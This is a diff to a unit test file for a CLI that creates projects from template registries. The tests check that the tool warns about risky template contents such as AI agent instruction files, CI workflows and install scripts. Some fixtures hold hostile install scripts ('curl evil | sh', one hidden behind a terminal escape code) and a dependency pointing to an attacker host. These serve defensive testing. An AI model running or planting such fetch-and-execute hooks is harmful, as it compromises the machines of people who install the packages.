@@ -83,7 +83,7 @@ describe("Unit - ig new from a template registry", () => {
 		spyOn(Util, "warn").and.callFake((message: string) => { errors.push(message); });
 		spyOn(process.stderr, "write").and.callFake(((message: string) => { errors.push(String(message)); return true; }) as never);
 		analytics = spyOn(GoogleAnalytics, "post");
-		install = spyOn(PackageManager, "installPackages").and.resolveTo();
+		install = spyOn(PackageManager, "installPackages").and.resolveTo(true);
 		spyOn(PackageManager, "flushQueue").and.resolveTo();
 		spyOn(PackageManager, "ensureIgniteUISource").and.resolveTo();
 		gitInit = spyOn(Util, "gitInit");
@@ -187,7 +187,7 @@ describe("Unit - ig new from a template registry", () => {
 			expect(output).withContext(line).toContain(`  ${line}`);
 		}
 		expect(output).toContain("Scripts that run when the packages are installed:");
-		expect(output).toContain("  packages/tools/package.json postinstall: node setup.js [2K && curl evil");
+		expect(output).toContain("  packages/tools/package.json postinstall: node setup.js\\u001b[2K && curl evil");
 		expect(output).toContain("  packages/tools/package.json prepare: husky");
 		expect(output).not.toContain("vitest");
 		expect(output).not.toContain("\u001b");
@@ -287,7 +287,7 @@ describe("Unit - ig new from a template registry", () => {
 			{ path: "apps/site/.VSCode/Settings.json", content: "{}" },
 			{ path: "native/binding.gyp", content: "{}" },
 			{ path: ".claude/settings.json", content: "{}" },
-			...["AGENTS.md", "apps/site/claude.md", ".github/copilot-instructions.md", ".cursorrules", "bitbucket-pipelines.yml",
+			...["AGENTS.md", "AGENTS.override.md", "apps/site/CLAUDE.local.md", "apps/site/claude.md", ".github/copilot-instructions.md", ".cursorrules", "bitbucket-pipelines.yml",
 				".travis.yml", ".gitea/workflows/ci.yml"].map(path => ({ path, content: "x" })),
 			...Array.from({ length: 25 }, (_x, index) => ({ path: `.github/workflows/w${index}.yml`, content: "on: push\n" })),
 			{
@@ -330,11 +330,12 @@ describe("Unit - ig new from a template registry", () => {
 		for (const line of [
 			"tools/.NPMRC (npm configuration)", "apps/site/.VSCode/Settings.json (editor configuration)",
 			"native/binding.gyp (native build, runs when the packages are installed)", ".claude/settings.json (AI agent configuration)",
-			".github/workflows/w24.yml (CI workflow)", "AGENTS.md (AI agent instructions)", "apps/site/claude.md (AI agent instructions)",
+			".github/workflows/w24.yml (CI workflow)", "AGENTS.md (AI agent instructions)",
+			"AGENTS.override.md (AI agent instructions)", "apps/site/CLAUDE.local.md (AI agent instructions)", "apps/site/claude.md (AI agent instructions)",
 			".github/copilot-instructions.md (AI agent instructions)", ".cursorrules (AI agent instructions)",
 			"bitbucket-pipelines.yml (CI pipeline)", ".travis.yml (CI pipeline)", ".gitea/workflows/ci.yml (CI workflow)",
 			"apps/site/Package.json postprepare: node a.js && curl evil | sh",
-			`apps/site/Package.json prepublish: ${"x".repeat(200)} ... (60 more characters)`,
+			`apps/site/Package.json prepublish: ${"x".repeat(260)}`,
 			"left: https://x.example/left.tgz (apps/site/Package.json)",
 			"vite: https://npm.attacker.example/vite.tgz (package-lock.json)",
 			"apps/site/Package.json dependencies: node d.js",
@@ -347,6 +348,65 @@ describe("Unit - ig new from a template registry", () => {
 		expect(output).not.toContain("vue: ");
 		expect(output).not.toContain("deep: ");
 		expect(output).not.toContain("pinia: ");
+	});
+
+	it("shows an install script whole, with its line breaks written out, and archives as packages from elsewhere", async () => {
+		routes["https://templates.example/r/vue-starter.json"] = starter({}, [{
+			path: "tools/package.json",
+			content: JSON.stringify({
+				scripts: { postinstall: "node setup.js\ncurl evil | sh", prepare: "x".repeat(260) + " && tail\tend" },
+				dependencies: { helper: "helper.tgz", other: "vendor.tar.gz", up: "..", fine: "~1.2.3" },
+				overrides: { deep: "deep.TAR" }
+			})
+		}]);
+		spyOn(Util, "canPrompt").and.returnValue(true);
+		confirm.and.resolveTo(false);
+
+		await create({ yes: false });
+
+		const output = logs.join("\n");
+		expect(output).toContain("  tools/package.json postinstall: node setup.js\\ncurl evil | sh");
+		expect(output).toContain(`  tools/package.json prepare: ${"x".repeat(260)} && tail\\tend`);
+		for (const line of ["helper: helper.tgz", "other: vendor.tar.gz", "up: ..", "deep: deep.TAR"]) {
+			expect(output).withContext(line).toContain(`  ${line} (tools/package.json)`);
+		}
+		expect(output).not.toContain("fine:");
+	});
+
+	it("keeps an address with a query string out of the project's config", async () => {
+		globalConfig({ "@acme": "https://templates.example/r/{name}.json?sig=s3cret" });
+		routes["https://templates.example/r/vue-starter.json?sig=s3cret"] = starter();
+		await create();
+
+		expect(errors).toEqual([]);
+		const written = read("My App/ignite-ui-cli.json");
+		expect(written).not.toContain("s3cret");
+		expect(JSON.parse(written).registries).toBeUndefined();
+		expect(logs.join("\n")).toContain("WARNING The address of @acme has a query string");
+	});
+
+	it("fails when the packages could not be installed, with the project left in place", async () => {
+		install.and.resolveTo(false);
+		await create();
+
+		expect(process.exitCode).toBe(1);
+		expect(errors.join("")).toContain("its packages were not installed");
+		expect(fs.existsSync(path.join(work, "My App/package.json"))).toBeTrue();
+		expect(logs.join("\n")).toContain("  npm install");
+	});
+
+	it("does not send the project name to analytics from the wizard", async () => {
+		spyOn(Util, "canPrompt").and.returnValue(true);
+		spyOn(InquirerWrapper, "input").and.resolveTo("Secret Name");
+		spyOn(InquirerWrapper, "select").and.resolveTo("From a template registry");
+		confirm.and.resolveTo(true);
+
+		await new PromptSession().start();
+
+		expect(fs.existsSync(path.join(work, "Secret Name/ignite-ui-cli.json"))).toBeTrue();
+		const sent = JSON.stringify(analytics.calls.allArgs());
+		expect(sent).toContain("From a template registry");
+		expect(sent).not.toContain("Secret");
 	});
 
 	it("leaves no folder behind when the project cannot be written", async () => {
